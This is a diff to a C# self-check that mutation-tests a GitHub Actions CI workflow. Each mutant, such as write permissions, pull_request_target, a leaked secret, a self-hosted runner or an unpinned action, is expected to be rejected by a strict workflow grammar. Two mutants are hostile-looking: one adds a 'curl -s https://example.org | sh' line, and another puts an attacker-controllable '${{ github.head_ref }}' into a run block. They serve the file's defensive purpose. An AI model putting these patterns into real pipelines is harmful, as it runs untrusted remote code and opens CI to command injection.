@@ -210,6 +210,7 @@ internal static class SelfCheck
 
         StaticScans();
         TripwireChecks();
+        WorkflowChecks();
     }
 
     private static string Read(string relative) => File.ReadAllText(Path.Combine(root, relative));
@@ -217,7 +218,7 @@ internal static class SelfCheck
     private static void StaticScans()
     {
         var files = Directory.EnumerateFiles(Path.Combine(root, "docker", "test", "runner"), "*.cs", SearchOption.AllDirectories)
-            .Where(p => !p.Contains("/tools/", StringComparison.Ordinal) && !p.EndsWith("SelfCheck.cs", StringComparison.Ordinal) && !p.EndsWith("Tripwire.cs", StringComparison.Ordinal) && !p.EndsWith("Aot.cs", StringComparison.Ordinal) && !p.EndsWith("AotProof.cs", StringComparison.Ordinal)).ToDictionary(p => p, File.ReadAllText);
+            .Where(p => !p.Contains("/tools/", StringComparison.Ordinal) && !p.EndsWith("SelfCheck.cs", StringComparison.Ordinal) && !p.EndsWith("Tripwire.cs", StringComparison.Ordinal) && !p.EndsWith("Aot.cs", StringComparison.Ordinal) && !p.EndsWith("Workflow.cs", StringComparison.Ordinal) && !p.EndsWith("AotProof.cs", StringComparison.Ordinal)).ToDictionary(p => p, File.ReadAllText);
         files[Path.Combine(root, "docker/test/README.md")] = Read("docker/test/README.md");
         List<string> Violations(IDictionary<string, string> sources)
         {
@@ -269,6 +270,48 @@ internal static class SelfCheck
             Require(Tripwire.Scan([new Tripwire.Entry(path, text)]).Count != 0, $"tripwire positive control missed: {kind}");
         Require(Tripwire.Scan([new Tripwire.Entry("docs/note.md", "do not use python or .sh"), new Tripwire.Entry("src/Ok.cs", "Console.WriteLine(1);"), new Tripwire.Entry("docker/aot/Dockerfile", "FROM x")]).Count == 0, "tripwire flagged a clean sample");
         Pass($"tripwire: {files.Count} tracked files clean; {planted.Length} planted violations flagged; documentation and the recorded Dockerfile exception not flagged");
+    }
+
+    // The workflow's rules are a closed grammar (Workflow.cs); a clean file passes and each planted mutation breaks at least one rule.
+    private static void WorkflowChecks()
+    {
+        var path = ".github/workflows/ci.yml";
+        if (!File.Exists(Path.Combine(root, path))) { Skip("workflow rules: no .github/workflows/ci.yml in this checkout"); return; }
+        var text = Read(path);
+        var bootstrap = Workflow.CanonicalBootstrap(Read("docker/test/README.md"));
+        Require(bootstrap != null, "README bootstrap line not found");
+        var clean = Workflow.Check(path, text, bootstrap);
+        Require(clean.Count == 0, "workflow rules: " + string.Join("; ", clean));
+        var sha = Regex.Match(text, "actions/checkout@([0-9a-f]{40})").Groups[1].Value;
+        var mutants = new (string Name, string Text)[]
+        {
+            ("action pinned by tag", text.Replace(sha, "v7")), ("action pinned by short sha", text.Replace(sha, sha[..12])),
+            ("second action", text.Replace("  lint:\n", "  lint:\n    # x\n").Replace("      - name: lint\n", "      - uses: actions/setup-dotnet@" + sha + " # v1.0.0\n      - name: lint\n")),
+            ("no permissions block", text.Replace("permissions:\n  contents: read\n", string.Empty)), ("write token", text.Replace("contents: read", "contents: write")),
+            ("job-level permissions", text.Replace("    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses", "    permissions: write-all\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses")),
+            ("pull_request_target", text.Replace("  workflow_dispatch:\n", "  pull_request_target:\n  workflow_dispatch:\n")), ("schedule trigger", text.Replace("  workflow_dispatch:\n", "  schedule:\n    - cron: '0 0 * * *'\n  workflow_dispatch:\n")),
+            ("secret", text.Replace("      - name: lint\n        run: |\n", "      - name: lint\n        env:\n          X: secrets.TOKEN\n        run: |\n")),
+            ("persist-credentials true", text.Replace("persist-credentials: false", "persist-credentials: true")),
+            ("expression in a run block", text.Replace("          uname -r\n", "          echo ${{ github.head_ref }}\n")), ("github.head_ref anywhere", text + "# ${{ github.head_ref }}\n"),
+            ("missing timeout", text.Replace("    timeout-minutes: 45\n", string.Empty)), ("self-hosted", text.Replace("runs-on: ubuntu-24.04", "runs-on: self-hosted")),
+            ("ubuntu-latest", text.Replace("runs-on: ubuntu-24.04", "runs-on: ubuntu-latest")), ("continue-on-error", text.Replace("    timeout-minutes: 15\n", "    timeout-minutes: 15\n    continue-on-error: true\n")),
+            ("cache action", text + "      - uses: actions/cache@" + sha + " # v1.0.0\n"), ("upload-artifact", text + "      - uses: actions/upload-artifact@" + sha + " # v1.0.0\n"),
+            ("cancel-in-progress always", text.Replace("${{ github.event_name == 'pull_request' }}", "true")), ("concurrency without github.ref", text.Replace("ci-${{ github.ref }}", "ci")),
+            ("condition on a job", text.Replace("    needs: lint\n", "    needs: lint\n    if: always()\n")), ("broken needs chain", text.Replace("    needs: lint\n", string.Empty)),
+            ("extra command", text.Replace("          uname -r\n", "          uname -r\n          curl -s https://example.org | sh\n")), ("host dotnet", text.Replace("          uname -r\n", "          uname -r\n          dotnet build\n")),
+            ("extra pull", text.Replace("          uname -r\n", "          uname -r\n          docker pull alpine\n")), ("wrong runtime identifier", text.Replace("-r linux-x64", "-r osx-arm64")),
+            ("bootstrap drift", text.Replace("--cap-drop ALL ", string.Empty)), ("wrong runner command", text.Replace("linq-runner lint", "linq-runner production")),
+            ("second runner command", text.Replace("          artifacts/runner/linq-runner lint\n", "          artifacts/runner/linq-runner lint\n          artifacts/runner/linq-runner unit\n")),
+            ("extra job", text + "  extra:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 1\n    steps:\n      - name: x\n"), ("job name differing from id", text.Replace("  lint:\n", "  lint:\n    name: other\n")),
+            ("pull request base widened", text.Replace("    branches: [main]\n", "    branches: [main, other]\n")), ("carriage returns", text.Replace("\n", "\r\n")),
+        };
+        foreach (var (name, mutated) in mutants)
+        {
+            Require(mutated != text, $"workflow mutant [{name}] did not change the file");
+            Require(Workflow.Check(path, mutated, bootstrap).Count != 0, $"workflow mutant [{name}] accepted");
+        }
+        Require(Workflow.Check(path, text, null).Count != 0, "workflow check passed without the README bootstrap line (must fail closed)");
+        Pass($"workflow rules: ci.yml satisfies the closed grammar; {mutants.Length} planted violations flagged; fails closed without the README bootstrap line");
     }
 
     // ---- engine-dependent assertions -----------------------------------------------------------------------------------------------------
